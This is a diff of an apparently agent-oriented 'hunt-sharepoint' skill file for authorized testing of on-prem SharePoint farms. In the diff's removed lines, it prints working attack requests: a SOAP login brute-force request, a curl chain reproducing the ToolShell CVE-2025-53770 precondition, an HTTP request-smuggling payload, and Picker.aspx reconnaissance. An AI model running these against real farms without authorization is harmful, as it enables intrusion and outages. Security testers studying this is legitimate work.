@@ -1,6 +1,7 @@
 ---
 name: hunt-sharepoint
-description: Hunt Microsoft SharePoint Server (2013/2016/2019/Subscription Edition) on-prem farms — anonymous endpoint enumeration, version disclosure, legacy SOAP login bypass (Authentication.asmx), ToolShell precondition chain (CVE-2025-53770), SafeControl reflection enumeration via Picker.aspx, NTLM Type-2 AD topology disclosure, custom-branding module discovery, EoL farm permanent-CVE-window exploitation, FormDigest anonymous issuance, file-extension blocklist NOT-an-oracle pattern, custom-zone Forms auth bridging on-prem AD. Use when target has SharePoint headers (SPRequestGuid, X-MS-InvokeApp, X-SharePointHealthScore, MicrosoftSharePointTeamServices) or paths (/_layouts/15/, /_vti_bin/, /_api/, /_catalogs/).
+description: "Use when hunting SharePoint on-prem."
+version: 1.1.0
 sources: github, authorized-engagement
 report_count: 1
 ---
@@ -255,79 +256,6 @@ HelpWindowKey('WSSEndUser_troubleshooting                  (anonymous error.aspx
 
 ---
 
-## Payload & Detection Patterns
-
-**Authentication.asmx Login (the canonical brute-force endpoint):**
-```xml
-POST /_vti_bin/Authentication.asmx HTTP/1.1
-Host: target.example
-Content-Type: text/xml; charset=utf-8
-SOAPAction: http://schemas.microsoft.com/sharepoint/soap/Login
-Content-Length: 376
-
-<?xml version="1.0" encoding="utf-8"?>
-<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
-  <soap:Body>
-    <Login xmlns="http://schemas.microsoft.com/sharepoint/soap/">
-      <username>USERNAME</username>
-      <password>PASSWORD</password>
-    </Login>
-  </soap:Body>
-</soap:Envelope>
-```
-Response codes:
-- `<ErrorCode>NoError</ErrorCode>` → auth success; `<CookieName>FedAuth</CookieName>` and `<TimeoutSeconds>...</TimeoutSeconds>` follow
-- `<ErrorCode>PasswordNotMatch</ErrorCode>` → auth fail (uniform for non-existent users too — no enum leak via error string)
-- 500 + `<faultstring>Value cannot be null. Parameter name: userName</faultstring>` → empty username
-
-**ToolShell precondition reproduction:**
-```bash
-# Step 1: anon GET ToolPane.aspx
-TP=$(curl -sk "https://target.example/_layouts/15/ToolPane.aspx?DisplayMode=Edit")
-echo "$TP" | grep -oE '__VIEWSTATEENCRYPTED" id="__VIEWSTATEENCRYPTED" value="[^"]*"'
-# If value="" → precondition
-
-# Step 2: anon FormDigest
-DIGEST=$(curl -sk -X POST "https://target.example/_api/contextinfo" \
-  -H "Accept: application/json;odata=verbose" \
-  | jq -r '.d.GetContextWebInformation.FormDigestValue')
-echo "Digest: ${DIGEST:0:40}..."
-
-# Step 3: anon POST ToolPane with digest
-curl -sk -X POST -H "X-RequestDigest: $DIGEST" \
-  --data "MSOSPWebPartManager_DisplayModeName=Browse&MSOTlPn_Button=none" \
-  "https://target.example/_layouts/15/ToolPane.aspx?DisplayMode=Edit" \
-  -w "\ncode=%{http_code} size=%{size_download}\n"
-```
-
-**HTTP TE.CL smuggling on AWS ELB + SP IIS back-end** (consistent on SP farms behind AWS ELB):
-```
-POST /_layouts/15/blank.htm HTTP/1.1
-Host: target.example
-Content-Length: 4
-Transfer-Encoding: chunked
-
-5c
-GPOST /404 HTTP/1.1
-Host: x
-Content-Length: 15
-
-x=1
-0
-
-```
-Expected back-end hang: ~12 s vs ~0.16 s baseline (consistent across 5 trials). Obfuscation variants (`Transfer-Encoding : chunked`, `transfer-encoding: chunked`, trailing-space, mixed-case) produce a similar ~6 s hang.
-
-**Picker.aspx SafeControl recon:**
-```bash
-curl -sk "https://target.example/_layouts/15/Picker.aspx?PickerDialogType=Microsoft.SharePoint.WebPartPages.DataFormWebPart&typeName=System.String" \
-  | grep -oE "<title>[^<]+</title>"
-# "Only PickerDialog types..." = exists, not whitelisted
-# "Could not load type..."    = does not exist
-```
-
----
-
 ## Common Root Causes
 
 1. **`/_vti_bin/Authentication.asmx` left enabled on the public-zone IIS binding.** SharePoint admins enable Forms auth on a custom login UI and don't realise the legacy SOAP Login endpoint is independently reachable.
@@ -427,6 +355,13 @@ Same target. Feeding `Microsoft.SharePoint.WebPartPages.DataFormWebPart` (the ca
 - **Engagement-type confirmation before treating hygiene findings as bug-bounty submissions** → see `bb-methodology` PART 0 Mode-Confirmation Gate.
 
 ---
+
+
+## Reference index
+
+| Topic | File |
+|---|---|
+| Payload & Detection Patterns | [references/payloads.md](references/payloads.md) |
 
 ## Related Skills & Chains
 
